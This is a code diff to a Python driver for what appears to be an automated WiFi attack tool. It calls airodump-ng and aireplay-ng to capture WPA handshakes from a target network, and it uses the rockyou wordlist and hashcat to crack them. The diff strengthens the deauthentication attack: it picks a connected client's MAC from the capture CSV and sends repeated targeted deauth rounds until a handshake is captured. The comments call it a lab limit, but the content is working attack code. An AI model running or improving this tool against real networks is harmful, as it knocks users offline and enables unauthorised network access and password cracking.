@@ -25,7 +25,8 @@ import contract as C
 Emit = Callable[[dict], Awaitable[None]]
 
 SCAN_SECONDS = 15
-DEAUTH_LIMIT = 5                         # limite de laboratorio
+DEAUTH_LIMIT = 10                        # paquetes por rafaga (laboratorio)
+DEAUTH_ROUNDS = 6                        # rondas de deauth dirigido
 HANDSHAKE_TIMEOUT = 60
 DEFAULT_WORDLIST = "/usr/share/wordlists/rockyou.txt"
 _IS_WIN = sys.platform.startswith("win")
@@ -526,25 +527,35 @@ class LinuxDriver(BaseDriver):
         cap_cmd = f"airodump-ng -c {ch} --bssid {bssid} -w {self.hs_prefix} {self.mon}"
         await emit(C.ev_command_exec("handshake", cap_cmd))
         cap = await self._spawn("handshake", cap_cmd)
-        await asyncio.sleep(3)
+        await asyncio.sleep(4)  # deja que airodump registre clientes
 
-        # Deauth controlado para forzar la reconexion y soltar el handshake.
-        await emit(C.ev_step_status("deauth", "running"))
-        target_c = f"-c {station} " if station else ""
-        await self._sh(emit, "deauth",
-                       f"aireplay-ng --deauth {packets} -a {bssid} {target_c}{self.mon}")
-        await emit(C.ev_step_status("deauth", "ok", f"límite {packets} paquetes"))
-
-        # Esperar handshake.
         cap_file = f"{self.hs_prefix}-01.cap"
-        waited = 0
+        csv_file = f"{self.hs_prefix}-01.csv"
+
+        # Deauth DIRIGIDO a un cliente (-c): mucho mas efectivo que broadcast,
+        # sobre todo con inyeccion floja (MT7601U). Reintenta en varias rondas y
+        # comprueba el handshake entre rondas.
+        await emit(C.ev_step_status("deauth", "running"))
+        client = station or _first_client(csv_file, bssid)
         got = False
-        while waited < HANDSHAKE_TIMEOUT and not self._stop:
-            await asyncio.sleep(4)
-            waited += 4
-            if await self._has_handshake(cap_file, bssid):
-                got = True
-                break
+        rounds = 0
+        while not got and rounds < DEAUTH_ROUNDS and not self._stop:
+            rounds += 1
+            if not client:
+                client = _first_client(csv_file, bssid)  # reintenta detectar cliente
+            tgt = f"-c {client} " if client else ""
+            await self._sh(emit, "deauth",
+                           f"aireplay-ng --deauth {packets} -a {bssid} {tgt}{self.mon}")
+            await emit(C.ev_log("deauth",
+                                f"Deauth -> {('cliente ' + client) if client else 'broadcast (aun sin cliente)'}"))
+            for _ in range(3):
+                if self._stop:
+                    break
+                await asyncio.sleep(3)
+                if await self._has_handshake(cap_file, bssid):
+                    got = True
+                    break
+        await emit(C.ev_step_status("deauth", "ok", f"{rounds} ronda(s), {packets} paq."))
         await self._kill(cap)
 
         if got:
@@ -553,7 +564,7 @@ class LinuxDriver(BaseDriver):
             await emit(C.ev_log("handshake", "WPA handshake capturado."))
             await emit(C.ev_step_status("handshake", "ok"))
         else:
-            await emit(C.ev_log("handshake", "No se capturó handshake (sin clientes activos?).", "warn"))
+            await emit(C.ev_log("handshake", "No se capturó handshake (¿sin clientes conectados?).", "warn"))
             await emit(C.ev_step_status("handshake", "warn"))
 
     async def _has_handshake(self, cap_file: str, bssid: str) -> bool:
@@ -637,6 +648,27 @@ def _parse_airodump_csv(path: str) -> list[dict[str, Any]]:
             "wps": False,
         })
     return nets
+
+
+def _first_client(csv_path: str, bssid: str) -> str | None:
+    """Del CSV de airodump, devuelve la MAC de un cliente ASOCIADO al BSSID dado
+    (sección de estaciones), para hacer deauth dirigido. None si no hay."""
+    if not os.path.exists(csv_path):
+        return None
+    try:
+        with open(csv_path, "r", encoding="utf-8", errors="replace") as fh:
+            content = fh.read()
+    except OSError:
+        return None
+    parts = re.split(r"\r?\n\s*\r?\n", content)
+    sta_block = parts[1] if len(parts) > 1 else ""
+    target = bssid.upper()
+    for line in sta_block.splitlines()[1:]:
+        cols = [c.strip() for c in line.split(",")]
+        # Station MAC, First seen, Last seen, Power, # packets, BSSID, Probes
+        if len(cols) > 5 and ":" in cols[0] and cols[5].upper() == target:
+            return cols[0].upper()
+    return None
 
 
 def _parse_hashcat_status(line: str) -> tuple[float | None, str | None]:
